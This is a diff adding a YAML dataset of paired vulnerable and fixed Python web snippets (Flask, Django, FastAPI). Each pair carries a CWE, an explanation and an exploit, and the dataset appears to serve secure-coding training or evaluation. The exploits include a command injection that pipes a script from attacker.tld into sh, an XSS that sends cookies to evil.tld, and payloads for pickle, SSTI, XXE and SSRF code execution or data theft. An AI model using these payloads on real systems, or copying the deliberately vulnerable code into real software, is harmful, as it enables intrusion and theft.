@@ -1,0 +1,623 @@
+# Curated vulnerable / fixed pairs - Python (Flask, Django, FastAPI).
+# `# VULN` marks the vulnerable line(s); markers are stripped before the code is used anywhere.
+
+- id: py-flask-sqli-fstring
+  language: python
+  framework: flask
+  cwe: CWE-89
+  severity: critical
+  title: SQL query built with an f-string from a query parameter
+  vulnerable: |
+    @app.get("/users/search")
+    def search_users():
+        name = request.args.get("name", "")
+        sql = f"SELECT id, email FROM users WHERE name = '{name}'"  # VULN
+        rows = db.execute(sql).fetchall()
+        return jsonify([dict(r) for r in rows])
+  fixed: |
+    @app.get("/users/search")
+    def search_users():
+        name = request.args.get("name", "")
+        rows = db.execute("SELECT id, email FROM users WHERE name = ?", (name,)).fetchall()
+        return jsonify([dict(r) for r in rows])
+  explanation: >-
+    The name query parameter is interpolated into the SQL text, so a quote in the input ends the string
+    literal and the rest of the input is executed as SQL.
+  exploit: >-
+    GET /users/search?name=' UNION SELECT username, password_hash FROM admins--
+  fix: >-
+    Use a parameterized query (placeholder plus bound parameter tuple) so the driver never parses data as SQL.
+
+- id: py-django-raw-sqli
+  language: python
+  framework: django
+  cwe: CWE-89
+  severity: critical
+  title: Django raw() query with percent-formatting and user-controlled ORDER BY
+  vulnerable: |
+    def product_list(request):
+        order = request.GET.get("order", "name")
+        category = request.GET.get("category", "")
+        products = Product.objects.raw(
+            "SELECT * FROM shop_product WHERE category = '%s' ORDER BY %s" % (category, order)  # VULN
+        )
+        return render(request, "products.html", {"products": products})
+  fixed: |
+    ALLOWED_ORDER = {"name", "price", "-price", "created"}
+
+    def product_list(request):
+        order = request.GET.get("order", "name")
+        if order not in ALLOWED_ORDER:
+            order = "name"
+        category = request.GET.get("category", "")
+        products = Product.objects.filter(category=category).order_by(order)
+        return render(request, "products.html", {"products": products})
+  explanation: >-
+    Python string formatting builds the SQL before Django sees it, so both category and order are injected
+    verbatim. ORDER BY cannot be parameterized at all, it needs an allow-list.
+  exploit: >-
+    ?category=x' UNION SELECT id, username, password, 1, 1 FROM auth_user--
+  fix: >-
+    Use the ORM (filter/order_by) or raw() with params=[...], and map sort fields through an allow-list.
+
+- id: py-subprocess-shell
+  language: python
+  framework: flask
+  cwe: CWE-78
+  severity: critical
+  title: subprocess.run with shell=True and an f-string command
+  vulnerable: |
+    @app.post("/tools/dns")
+    def dns_lookup():
+        domain = request.form["domain"]
+        result = subprocess.run(f"nslookup {domain}", shell=True, capture_output=True, text=True)  # VULN
+        return {"output": result.stdout}
+  fixed: |
+    DOMAIN_RE = re.compile(r"^(?:[a-zA-Z0-9](?:[a-zA-Z0-9-]{0,61}[a-zA-Z0-9])?\.)+[a-zA-Z]{2,63}$")
+
+    @app.post("/tools/dns")
+    def dns_lookup():
+        domain = request.form["domain"]
+        if not DOMAIN_RE.fullmatch(domain):
+            abort(400)
+        result = subprocess.run(["nslookup", domain], capture_output=True, text=True, timeout=10)
+        return {"output": result.stdout}
+  explanation: >-
+    The form value is placed inside a shell command line. Shell metacharacters such as ; | && or $( ) let
+    the attacker run arbitrary commands with the web server's privileges.
+  exploit: >-
+    domain=example.com; curl http://attacker.tld/x.sh | sh
+  fix: >-
+    Pass an argument list without shell=True and validate the value against a strict allow-list pattern.
+
+- id: py-pickle-cookie
+  language: python
+  framework: flask
+  cwe: CWE-502
+  severity: critical
+  title: pickle.loads on a base64 cookie value
+  vulnerable: |
+    @app.get("/dashboard")
+    def dashboard():
+        raw = request.cookies.get("prefs", "")
+        prefs = pickle.loads(base64.b64decode(raw)) if raw else {}  # VULN
+        return render_template("dashboard.html", prefs=prefs)
+  fixed: |
+    @app.get("/dashboard")
+    def dashboard():
+        raw = request.cookies.get("prefs", "")
+        try:
+            prefs = json.loads(raw) if raw else {}
+        except ValueError:
+            prefs = {}
+        if not isinstance(prefs, dict):
+            prefs = {}
+        return render_template("dashboard.html", prefs={k: prefs[k] for k in ("theme", "lang") if k in prefs})
+  explanation: >-
+    Cookies are fully attacker controlled and unpickling runs __reduce__ callables, so a crafted cookie
+    executes arbitrary code during deserialization.
+  exploit: >-
+    Cookie prefs=base64(pickle.dumps(obj)) where obj.__reduce__ returns (os.system, ("id > /tmp/pwned",))
+  fix: >-
+    Never unpickle untrusted data; store JSON (or a signed session) and validate the expected keys.
+
+- id: py-yaml-unsafe-load
+  language: python
+  framework: flask
+  cwe: CWE-502
+  severity: critical
+  title: yaml.load with the full Loader on an uploaded file
+  vulnerable: |
+    @app.post("/admin/import-config")
+    @login_required
+    def import_config():
+        config = yaml.load(request.files["config"].read(), Loader=yaml.Loader)  # VULN
+        apply_settings(config)
+        return {"status": "imported"}
+  fixed: |
+    @app.post("/admin/import-config")
+    @login_required
+    def import_config():
+        config = yaml.safe_load(request.files["config"].read())
+        if not isinstance(config, dict):
+            abort(400)
+        apply_settings(config)
+        return {"status": "imported"}
+  explanation: >-
+    yaml.Loader can construct arbitrary Python objects (python/object/apply tags), so a malicious YAML
+    document executes code when it is loaded.
+  exploit: >-
+    Upload a file containing  !!python/object/apply:os.system ["id"]
+  fix: >-
+    Use yaml.safe_load (SafeLoader) and validate the resulting structure.
+
+- id: py-flask-ssti
+  language: python
+  framework: flask
+  cwe: CWE-1336
+  severity: critical
+  title: User input concatenated into a Jinja2 template string
+  vulnerable: |
+    @app.get("/greet")
+    def greet():
+        name = request.args.get("name", "guest")
+        template = "<h1>Hello " + name + "!</h1>"  # VULN
+        return render_template_string(template)  # VULN
+  fixed: |
+    @app.get("/greet")
+    def greet():
+        name = request.args.get("name", "guest")
+        return render_template_string("<h1>Hello {{ name }}!</h1>", name=name)
+  explanation: >-
+    The input becomes part of the template source, so Jinja2 evaluates expressions in it. Template
+    injection gives access to Python objects and leads to remote code execution.
+  exploit: >-
+    /greet?name={{ cycler.__init__.__globals__.os.popen('id').read() }}
+  fix: >-
+    Keep templates static and pass user data as template variables, which are auto-escaped.
+
+- id: py-path-traversal-send-file
+  language: python
+  framework: flask
+  cwe: CWE-22
+  severity: high
+  title: os.path.join with a user file name passed to send_file
+  vulnerable: |
+    UPLOAD_DIR = "/var/app/uploads"
+
+    @app.get("/files")
+    def download():
+        filename = request.args["name"]
+        path = os.path.join(UPLOAD_DIR, filename)  # VULN
+        return send_file(path)
+  fixed: |
+    UPLOAD_DIR = "/var/app/uploads"
+
+    @app.get("/files")
+    def download():
+        filename = request.args["name"]
+        return send_from_directory(UPLOAD_DIR, secure_filename(filename))
+  explanation: >-
+    os.path.join does not stop ../ sequences and discards the base directory for absolute paths, so any
+    readable file on the server can be downloaded.
+  exploit: >-
+    GET /files?name=../../../etc/passwd   or   GET /files?name=/etc/shadow
+  fix: >-
+    Use send_from_directory (safe_join) or resolve the real path and verify it stays inside the base directory.
+
+- id: py-ssrf-requests
+  language: python
+  framework: flask
+  cwe: CWE-918
+  severity: high
+  title: Server-side request to an arbitrary user-supplied URL
+  vulnerable: |
+    @app.post("/api/preview")
+    def link_preview():
+        url = request.json["url"]
+        resp = requests.get(url, timeout=5)  # VULN
+        title = re.search(r"<title>(.*?)</title>", resp.text, re.S)
+        return {"title": title.group(1) if title else None}
+  fixed: |
+    ALLOWED_HOSTS = {"github.com", "www.youtube.com", "en.wikipedia.org"}
+
+    @app.post("/api/preview")
+    def link_preview():
+        url = request.json["url"]
+        parsed = urlparse(url)
+        if parsed.scheme != "https" or parsed.hostname not in ALLOWED_HOSTS:
+            abort(400, "host not allowed")
+        resp = requests.get(url, timeout=5, allow_redirects=False)
+        title = re.search(r"<title>(.*?)</title>", resp.text, re.S)
+        return {"title": title.group(1) if title else None}
+  explanation: >-
+    The server fetches any URL the client sends, letting attackers reach internal services and cloud
+    metadata endpoints from inside the network.
+  exploit: >-
+    {"url": "http://169.254.169.254/latest/meta-data/iam/security-credentials/"}
+  fix: >-
+    Allow-list schemes and hosts, disable redirects, and block private / link-local address ranges.
+
+- id: py-eval-calculator
+  language: python
+  framework: flask
+  cwe: CWE-95
+  severity: critical
+  title: eval() on a query parameter
+  vulnerable: |
+    @app.get("/calc")
+    def calculate():
+        expression = request.args.get("expr", "0")
+        result = eval(expression)  # VULN
+        return {"result": result}
+  fixed: |
+    OPS = {ast.Add: operator.add, ast.Sub: operator.sub, ast.Mult: operator.mul, ast.Div: operator.truediv}
+
+    def safe_eval(node):
+        if isinstance(node, ast.Constant) and isinstance(node.value, (int, float)):
+            return node.value
+        if isinstance(node, ast.BinOp) and type(node.op) in OPS:
+            return OPS[type(node.op)](safe_eval(node.left), safe_eval(node.right))
+        raise ValueError("unsupported expression")
+
+    @app.get("/calc")
+    def calculate():
+        expression = request.args.get("expr", "0")[:100]
+        return {"result": safe_eval(ast.parse(expression, mode="eval").body)}
+  explanation: >-
+    eval executes arbitrary Python, so the expression parameter is direct remote code execution.
+  exploit: >-
+    /calc?expr=__import__('os').popen('cat /etc/passwd').read()
+  fix: >-
+    Parse with ast and evaluate only an allow-list of node types and operators.
+
+- id: py-jwt-no-verify
+  language: python
+  framework: flask
+  cwe: CWE-347
+  severity: critical
+  title: PyJWT decode with signature verification disabled
+  vulnerable: |
+    def current_user():
+        token = request.headers.get("Authorization", "").removeprefix("Bearer ")
+        claims = jwt.decode(token, options={"verify_signature": False})  # VULN
+        return User.query.get(claims["sub"])
+  fixed: |
+    def current_user():
+        token = request.headers.get("Authorization", "").removeprefix("Bearer ")
+        try:
+            claims = jwt.decode(token, current_app.config["JWT_SECRET"], algorithms=["HS256"],
+                                options={"require": ["exp", "sub"]})
+        except jwt.InvalidTokenError:
+            abort(401)
+        return User.query.get(claims["sub"])
+  explanation: >-
+    Without signature verification anyone can forge a token with an arbitrary sub claim and impersonate
+    any user, including administrators.
+  exploit: >-
+    Authorization: Bearer <base64url({"alg":"none"}).base64url({"sub":"1"}).>
+  fix: >-
+    Verify the signature with the server key, pin the accepted algorithms and require exp.
+
+- id: py-fastapi-idor
+  language: python
+  framework: fastapi
+  cwe: CWE-639
+  severity: high
+  title: Invoice fetched by id without checking the owner
+  vulnerable: |
+    @router.get("/invoices/{invoice_id}")
+    def get_invoice(invoice_id: int, user: User = Depends(get_current_user), db: Session = Depends(get_db)):
+        invoice = db.query(Invoice).filter(Invoice.id == invoice_id).first()  # VULN
+        if invoice is None:
+            raise HTTPException(status_code=404)
+        return invoice
+  fixed: |
+    @router.get("/invoices/{invoice_id}")
+    def get_invoice(invoice_id: int, user: User = Depends(get_current_user), db: Session = Depends(get_db)):
+        invoice = (db.query(Invoice)
+                   .filter(Invoice.id == invoice_id, Invoice.owner_id == user.id)
+                   .first())
+        if invoice is None:
+            raise HTTPException(status_code=404)
+        return invoice
+  explanation: >-
+    The endpoint is authenticated but not authorized, any logged-in user can read every invoice by
+    iterating the numeric id (insecure direct object reference).
+  exploit: >-
+    GET /invoices/1, /invoices/2, ... with a normal user's token
+  fix: >-
+    Scope the query to the current user (owner_id == user.id) or check ownership before returning.
+
+- id: py-lxml-xxe
+  language: python
+  framework: flask
+  cwe: CWE-611
+  severity: high
+  title: lxml parser configured to resolve external entities
+  vulnerable: |
+    @app.post("/api/import")
+    def import_xml():
+        parser = etree.XMLParser(resolve_entities=True, load_dtd=True)  # VULN
+        doc = etree.fromstring(request.data, parser)
+        return {"items": [e.text for e in doc.iter("item")]}
+  fixed: |
+    from defusedxml.ElementTree import fromstring
+
+    @app.post("/api/import")
+    def import_xml():
+        doc = fromstring(request.data)
+        return {"items": [e.text for e in doc.iter("item")]}
+  explanation: >-
+    With DTD loading and entity resolution enabled an XML body can define external entities that read
+    local files or trigger requests to internal hosts.
+  exploit: >-
+    <!DOCTYPE r [<!ENTITY x SYSTEM "file:///etc/passwd">]><r><item>&x;</item></r>
+  fix: >-
+    Use defusedxml or an lxml parser with resolve_entities=False, no_network=True and load_dtd=False.
+
+- id: py-md5-password
+  language: python
+  framework: ""
+  cwe: CWE-916
+  severity: high
+  title: Passwords stored as unsalted MD5
+  vulnerable: |
+    def register(username, password):
+        digest = hashlib.md5(password.encode()).hexdigest()  # VULN
+        db.execute("INSERT INTO users (username, password_hash) VALUES (?, ?)", (username, digest))
+  fixed: |
+    ph = PasswordHasher()  # argon2-cffi
+
+    def register(username, password):
+        db.execute("INSERT INTO users (username, password_hash) VALUES (?, ?)", (username, ph.hash(password)))
+  explanation: >-
+    MD5 is fast and unsalted, so a leaked table is cracked with GPUs or rainbow tables in minutes.
+  exploit: >-
+    Dump the users table (e.g. via another bug) and run hashcat -m 0 against it.
+  fix: >-
+    Use a slow, salted password hash such as Argon2id, scrypt or bcrypt.
+
+- id: py-open-redirect-next
+  language: python
+  framework: flask
+  cwe: CWE-601
+  severity: medium
+  title: Login redirects to an unvalidated next parameter
+  vulnerable: |
+    @app.post("/login")
+    def login():
+        user = authenticate(request.form["username"], request.form["password"])
+        if user is None:
+            return render_template("login.html", error="invalid credentials"), 401
+        login_user(user)
+        return redirect(request.args.get("next", "/"))  # VULN
+  fixed: |
+    def is_safe_path(target):
+        parsed = urlparse(target)
+        return (not parsed.scheme and not parsed.netloc and target.startswith("/")
+                and not target.startswith("//") and "\\" not in target)
+
+    @app.post("/login")
+    def login():
+        user = authenticate(request.form["username"], request.form["password"])
+        if user is None:
+            return render_template("login.html", error="invalid credentials"), 401
+        login_user(user)
+        next_url = request.args.get("next", "/")
+        return redirect(next_url if is_safe_path(next_url) else "/")
+  explanation: >-
+    An attacker sends a login link whose next value points to a phishing site; after a real login the
+    victim is redirected there.
+  exploit: >-
+    https://app.example.com/login?next=https://evil.example.net/fake-login
+  fix: >-
+    Only redirect to relative paths (no scheme, no host, no // or backslash) or to an allow-list.
+
+- id: py-random-reset-token
+  language: python
+  framework: ""
+  cwe: CWE-338
+  severity: high
+  title: Password-reset token generated with the random module
+  vulnerable: |
+    def create_reset_token(user):
+        token = "".join(random.choice(string.ascii_letters + string.digits) for _ in range(16))  # VULN
+        db.execute("INSERT INTO reset_tokens (user_id, token) VALUES (?, ?)", (user.id, token))
+        send_reset_mail(user.email, token)
+  fixed: |
+    def create_reset_token(user):
+        token = secrets.token_urlsafe(32)
+        digest = hashlib.sha256(token.encode()).hexdigest()
+        db.execute("INSERT INTO reset_tokens (user_id, token_hash, expires_at) VALUES (?, ?, ?)",
+                   (user.id, digest, datetime.utcnow() + timedelta(minutes=30)))
+        send_reset_mail(user.email, token)
+  explanation: >-
+    random uses the Mersenne Twister, whose state can be recovered from observed outputs, making reset
+    tokens predictable.
+  exploit: >-
+    Collect several tokens for accounts you control, recover the PRNG state and predict the victim's token.
+  fix: >-
+    Use secrets.token_urlsafe, store only a hash of the token and give it a short expiry.
+
+- id: py-setattr-mass-assignment
+  language: python
+  framework: flask
+  cwe: CWE-915
+  severity: high
+  title: Every JSON field is copied onto the user model
+  vulnerable: |
+    @app.patch("/api/profile")
+    @login_required
+    def update_profile():
+        for key, value in request.get_json().items():
+            setattr(current_user, key, value)  # VULN
+        db.session.commit()
+        return {"status": "updated"}
+  fixed: |
+    EDITABLE = {"display_name", "bio", "avatar_url"}
+
+    @app.patch("/api/profile")
+    @login_required
+    def update_profile():
+        for key, value in request.get_json().items():
+            if key in EDITABLE and isinstance(value, str):
+                setattr(current_user, key, value[:500])
+        db.session.commit()
+        return {"status": "updated"}
+  explanation: >-
+    The client can set any attribute, including is_admin, role or balance, because no allow-list limits
+    which fields are writable.
+  exploit: >-
+    PATCH /api/profile  {"is_admin": true}
+  fix: >-
+    Copy only an explicit allow-list of editable fields (or use a schema / DTO).
+
+- id: py-pymongo-nosql-injection
+  language: python
+  framework: flask
+  cwe: CWE-943
+  severity: critical
+  title: MongoDB login query built from raw JSON values
+  vulnerable: |
+    @app.post("/api/login")
+    def api_login():
+        data = request.get_json()
+        user = db.users.find_one({"username": data["username"], "password": data["password"]})  # VULN
+        if user:
+            return {"token": issue_token(user)}
+        return {"error": "invalid"}, 401
+  fixed: |
+    @app.post("/api/login")
+    def api_login():
+        data = request.get_json()
+        username, password = data.get("username"), data.get("password")
+        if not isinstance(username, str) or not isinstance(password, str):
+            abort(400)
+        user = db.users.find_one({"username": username})
+        if user and check_password_hash(user["password_hash"], password):
+            return {"token": issue_token(user)}
+        return {"error": "invalid"}, 401
+  explanation: >-
+    JSON values can be objects, so the attacker sends query operators instead of strings and the
+    password condition becomes always true.
+  exploit: >-
+    {"username": "admin", "password": {"$ne": null}}
+  fix: >-
+    Require plain strings, query only by username and verify a password hash in code.
+
+- id: py-tarfile-extractall
+  language: python
+  framework: flask
+  cwe: CWE-22
+  severity: high
+  title: Uploaded tar archive extracted without a member filter
+  vulnerable: |
+    @app.post("/themes/upload")
+    def upload_theme():
+        archive = tarfile.open(fileobj=request.files["theme"].stream, mode="r:gz")
+        archive.extractall(THEMES_DIR)  # VULN
+        return {"status": "installed"}
+  fixed: |
+    @app.post("/themes/upload")
+    def upload_theme():
+        archive = tarfile.open(fileobj=request.files["theme"].stream, mode="r:gz")
+        archive.extractall(THEMES_DIR, filter="data")
+        return {"status": "installed"}
+  explanation: >-
+    Archive members may have names like ../../app/config.py, absolute paths or symlinks, so extraction
+    writes files outside the target directory (Tar/Zip Slip).
+  exploit: >-
+    Upload a theme.tar.gz containing a member named ../../../var/www/app/__init__.py
+  fix: >-
+    Use extractall(filter="data") (Python 3.12+ / 3.11.4+) or validate every member path before extracting.
+
+- id: py-withdraw-race
+  language: python
+  framework: flask
+  cwe: CWE-362
+  severity: high
+  title: Balance check and update are not atomic (double spend)
+  vulnerable: |
+    @app.post("/api/withdraw")
+    @login_required
+    def withdraw():
+        amount = Decimal(request.json["amount"])
+        account = Account.query.filter_by(user_id=current_user.id).one()
+        if amount <= 0 or account.balance < amount:
+            abort(400)
+        account.balance = account.balance - amount  # VULN
+        db.session.commit()
+        payout(current_user, amount)
+        return {"balance": str(account.balance)}
+  fixed: |
+    @app.post("/api/withdraw")
+    @login_required
+    def withdraw():
+        amount = Decimal(request.json["amount"])
+        if amount <= 0:
+            abort(400)
+        result = db.session.execute(
+            update(Account)
+            .where(Account.user_id == current_user.id, Account.balance >= amount)
+            .values(balance=Account.balance - amount)
+        )
+        if result.rowcount != 1:
+            db.session.rollback()
+            abort(400)
+        db.session.commit()
+        payout(current_user, amount)
+        return {"status": "ok"}
+  explanation: >-
+    Two parallel requests both read the old balance, both pass the check and both pay out, so the account
+    can be overdrawn (time-of-check / time-of-use race).
+  exploit: >-
+    Send 20 concurrent POST /api/withdraw requests for the full balance.
+  fix: >-
+    Make check and update one atomic conditional UPDATE (or lock the row with SELECT ... FOR UPDATE).
+
+- id: py-hardcoded-secrets
+  language: python
+  framework: flask
+  cwe: CWE-798
+  severity: high
+  title: Session secret and database password committed in source
+  vulnerable: |
+    app = Flask(__name__)
+    app.config["SECRET_KEY"] = "8f42a73054b1749f8f58848be5e6502c"  # VULN
+    app.config["SQLALCHEMY_DATABASE_URI"] = "postgresql://admin:Adm1nPass!@db.internal/shop"  # VULN
+  fixed: |
+    app = Flask(__name__)
+    app.config["SECRET_KEY"] = os.environ["SECRET_KEY"]
+    app.config["SQLALCHEMY_DATABASE_URI"] = os.environ["DATABASE_URL"]
+  explanation: >-
+    Anyone with access to the repository can forge Flask session cookies with the secret key and log in
+    to the database with the embedded credentials.
+  exploit: >-
+    flask-unsign --sign --cookie "{'user_id': 1, 'is_admin': True}" --secret 8f42a730...
+  fix: >-
+    Load secrets from the environment or a secret manager and rotate the leaked values.
+
+- id: py-reflected-xss-fstring
+  language: python
+  framework: flask
+  cwe: CWE-79
+  severity: medium
+  title: Search term reflected into HTML with an f-string
+  vulnerable: |
+    @app.get("/search")
+    def search():
+        q = request.args.get("q", "")
+        return f"<h2>Results for {q}</h2>" + render_results(q)  # VULN
+  fixed: |
+    @app.get("/search")
+    def search():
+        q = request.args.get("q", "")
+        return render_template("search.html", q=q, results=find_results(q))
+  explanation: >-
+    Returning a manually built HTML string bypasses Jinja2 auto-escaping, so script in the q parameter
+    runs in the victim's browser.
+  exploit: >-
+    /search?q=<script>fetch('//evil.tld/?c='+document.cookie)</script>
+  fix: >-
+    Render through an auto-escaping template or escape with markupsafe.escape before concatenating.
